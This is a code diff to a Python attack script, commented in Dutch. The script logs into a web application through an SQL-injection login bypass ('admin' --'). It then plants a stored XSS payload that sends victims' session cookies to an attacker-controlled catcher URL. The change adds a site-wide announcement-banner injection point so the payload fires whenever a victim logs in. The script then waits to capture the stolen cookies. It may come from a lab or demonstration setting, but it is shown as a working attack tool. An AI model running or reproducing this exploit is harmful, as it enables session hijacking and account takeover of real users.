@@ -89,14 +89,27 @@ def session_value(raw: str) -> str:
     return raw.strip()
 
 
-def plant_payload(base: str, catcher_url: str, user: str, pwd: str) -> bool:
+def plant_payload(base: str, catcher_url: str, user: str, pwd: str, vector: str) -> bool:
+    """Plant de cookie-exfil payload via het gekozen injectiepunt.
+
+    vector 'banner'  -> site-brede mededeling (/announcement): vuurt op de
+                        login- en dashboardpagina, dus de cookie wordt opgevangen
+                        zodra het slachtoffer inlogt.
+    vector 'notes'   -> teambericht (/notes): vuurt wanneer /notes geopend wordt.
+    """
     atk = requests.Session()
     atk.post(f"{base}/login", data={"username": user, "password": pwd}, timeout=20)
-    payload = (f'<script>new Image().src="{catcher_url}?c="'
-               f'+encodeURIComponent(document.cookie);</script>')
-    r = atk.post(f"{base}/notes", data={"content": payload}, timeout=20)
+    # Payload exfiltreert uitsluitend de session-cookie (document.cookie).
+    payload = (f'<script>if(document.cookie){{new Image().src="{catcher_url}?c="'
+               f'+encodeURIComponent(document.cookie);}}</script>')
+    if vector == "banner":
+        r = atk.post(f"{base}/announcement", data={"message": payload}, timeout=20)
+        where = "/announcement (mededeling-banner, login + dashboard)"
+    else:
+        r = atk.post(f"{base}/notes", data={"content": payload}, timeout=20)
+        where = "/notes (teambericht)"
     ok = r.status_code in (200, 302)
-    print(f"{_C.C}[2]{_C.X} XSS-payload geplant via /notes")
+    print(f"{_C.C}[2]{_C.X} XSS-payload geplant via {where}")
     print(f"    {_C.DIM}{payload}{_C.X}")
     return ok
 
@@ -119,6 +132,8 @@ def main():
     ap.add_argument("--attacker", default="admin' --", help="aanvaller-login (SQLi-bypass)")
     ap.add_argument("--attacker-pass", default="x")
     ap.add_argument("--secret", default="healthbridge2024")
+    ap.add_argument("--vector", choices=["banner", "notes"], default="banner",
+                    help="injectiepunt: banner (login+dashboard) of notes")
     ap.add_argument("--no-plant", action="store_true", help="payload niet opnieuw plaatsen")
     ap.add_argument("--timeout", type=int, default=0, help="max. wachttijd in sec (0 = oneindig)")
     ap.add_argument("--keep", action="store_true", help="blijf luisteren na eerste vangst")
@@ -132,12 +147,14 @@ def main():
           f"(payload-doel: {catcher_url})")
 
     if not a.no_plant:
-        if not plant_payload(base, catcher_url, a.attacker, a.attacker_pass):
+        if not plant_payload(base, catcher_url, a.attacker, a.attacker_pass, a.vector):
             print(f"{_C.R}[-] Kon payload niet plaatsen — controleer de app.{_C.X}")
             return 2
 
-    print(f"\n{_C.Y}[3] WACHTEN...{_C.X} Log nu in een browser in als een slachtoffer "
-          f"en open 'Berichten' (/notes).")
+    hint = ("en log in — de cookie wordt opgevangen zodra het dashboard laadt"
+            if a.vector == "banner" else "en open 'Berichten' (/notes)")
+    print(f"\n{_C.Y}[3] WACHTEN...{_C.X} Open de app in een browser als een slachtoffer "
+          f"{hint}.")
     print(f"    {_C.DIM}(Ctrl+C om te stoppen){_C.X}\n")
 
     seen = 0
